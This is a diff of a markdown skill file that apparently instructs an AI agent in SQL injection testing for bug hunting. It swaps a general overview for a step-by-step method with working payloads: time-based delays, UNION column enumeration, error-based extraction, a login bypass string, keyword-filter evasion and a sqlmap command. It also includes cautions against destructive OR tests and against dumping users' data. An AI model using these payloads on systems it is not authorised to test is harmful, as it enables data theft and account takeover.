@@ -3,75 +3,48 @@ name: sql-injection
 description: "SQL injection testing and exploitation. Use when a target may build SQL queries from user input."
 metadata:
   user-invocable: "true"
+  credit: "Start here: written for osm, with ideas from Claude-BugHunter by Sachin Sharma (CC BY 4.0), see LICENSES"
 ---
 
 # SQL Injection
 
-## Shortcut
+## Start here
 
-- Map any of the application endpoints that takes in user input
-- Insert test payload into these locations to discover whether they're vulnerable to SQL injections. if the input isn't vulnerable to classic SQL injections, try inferential techniques instead.
-- Use different SQL injection queries to extract information from the database.
-- Escalate the issue, try to expand your foothold.
+Use when a value of yours may end up in a query: search, filter, sort, id, login, report, also in JSON,
+cookies and headers.
 
-## Mechanisms
+Find it
+1. Baseline: send the normal value twice. If the answer changes by itself, compare only what doesn't.
+2. Break and mend: VALUE' (error, or an empty or different page), then VALUE'' (normal again). In a number:
+   ID-0 as before, ID-1 another row. Sort: ,1 works and ,999 fails; (CASE WHEN 1=1 THEN a ELSE b END).
+3. True against false: ' AND 1=1-- - and ' AND 1=2-- -. Twice each, same difference both times.
+   Also try closing with ") or ') and the comment # (MySQL).
+   Use AND, not OR, on a real target: OR 1=1 in an UPDATE or DELETE hits every row.
+4. Nothing visible: time. Ask for 0 and for 5 seconds; only a delay that follows the number counts.
+   MySQL ' AND SLEEP(5)-- -     Postgres ' AND 1=(SELECT 1 FROM pg_sleep(5))-- -
+   MSSQL '; WAITFOR DELAY '0:0:5'-- -     SQLite has none: use true/false.
+In osm, prove_injection (kind sql) does steps 2 to 4 for one parameter.
 
-SQL Injection (SQLi) is a code injection technique that exploits vulnerabilities in applications that dynamically construct SQL queries using user-supplied input. When successful, attackers can:
+Get data out, the fastest way that works
+- Rows show on the page: UNION. Count the columns first, a wrong count looks like "not vulnerable":
+  ' ORDER BY 1-- - and up until it fails (or UNION SELECT NULL, NULL,NULL ... up to 15). Then find the
+  visible ones: ' AND 1=2 UNION SELECT 'q1','q2','q3'-- -. Types matter in Postgres, MSSQL and Oracle: keep
+  NULL elsewhere. Oracle needs FROM dual.
+- Errors show: MySQL extractvalue(1,concat(0x7e,(SELECT ...))), Postgres CAST((SELECT ...) AS int).
+- Only yes or no, or time: substr() with a binary search over the character code, in a script.
+- Tables: information_schema.tables and .columns; SQLite: SELECT sql FROM sqlite_master.
+- A login: admin'-- - as the name.
+- Words are filtered: SeLeCt, selselectect, /**/ for a space, 0x61 or char() for a string; see waf-bypass.
+- sqlmap -u URL -p PARAM --batch for a parameter you have confirmed; not over a whole site.
+- Stored first, used later: a name such as x'y saved here can break another page.
 
-- Bypass authentication
-- Access sensitive data
-- Modify database data
-- Execute administrative operations
-- Potentially achieve remote code execution
+Proof
+- The database's version or current user in the answer, or a repeated true/false or 0/5 s difference. On a
+  real program one harmless value is enough: don't dump users' data.
 
-SQLi occurs when applications fail to properly validate, sanitize, or parameterize user input before incorporating it into SQL queries. The vulnerability exists in various forms:
-
-### Types of SQL Injection
-
-- **Error-based**: Extract data by forcing the database to generate error messages containing sensitive information
-- **Union-based**: Leverage the UNION operator to combine results from the original query with those from an injected query
-- **Boolean-based blind**: Infer information by observing whether query results differ based on injected Boolean conditions
-- **Time-based blind**: Deduce information by observing timing differences in responses when conditional time-delay functions are injected
-- **Out-of-band**: Extract data through alternative communication channels (DNS, HTTP requests)
-- **Second-order**: Occurs when user input is stored and later used unsafely in SQL queries
-- **Stored procedures**: Targeting vulnerable database stored procedures
-- **JSON‑based**: Abuse JSON operators/functions (->, ->>, JSON_EXTRACT, JSON_TABLE) to inject conditions or extract data where traditional syntax is filtered
-- **WebSocket-based**: SQL injection through WebSocket message payloads
-- **REST API Filter/Sort**: Injection via JSON filter and sort parameters that translate to SQL
-- **HTTP/2 Header Smuggling**: Bypassing WAFs via header manipulation before SQL payload delivery
-
-```mermaid
-graph TD
-    SQLi[SQL Injection Types] --> InBand[In-band SQLi]
-    SQLi --> Blind[Inferential/Blind SQLi]
-    SQLi --> OutOfBand[Out-of-band SQLi]
-
-    InBand --> Error[Error-based]
-    InBand --> Union[UNION-based]
-
-    Blind --> Boolean[Boolean-based]
-    Blind --> Time[Time-based]
-
-    OutOfBand --> DNS[DNS Exfiltration]
-    OutOfBand --> HTTP[HTTP Requests]
-
-    style SQLi fill:#b7b,stroke:#333,color:#333
-    style InBand fill:#afd,stroke:#333,color:#333
-    style Blind fill:#9f9,stroke:#333,color:#333
-    style OutOfBand fill:#f99,stroke:#333,color:#333
-```
-
-### Database Targets
-
-SQLi affects virtually all major database systems:
-
-- MySQL/MariaDB
-- Microsoft SQL Server
-- PostgreSQL
-- Oracle
-- SQLite
-- IBM DB2
-- NoSQL databases (MongoDB, Cassandra, etc.)
+Do not report
+- A 500 after ' with nothing more: it can be any error.
+- One slow answer. A block page of a firewall. A changed length on a page that changes anyway.
 
 ## Hunt
 
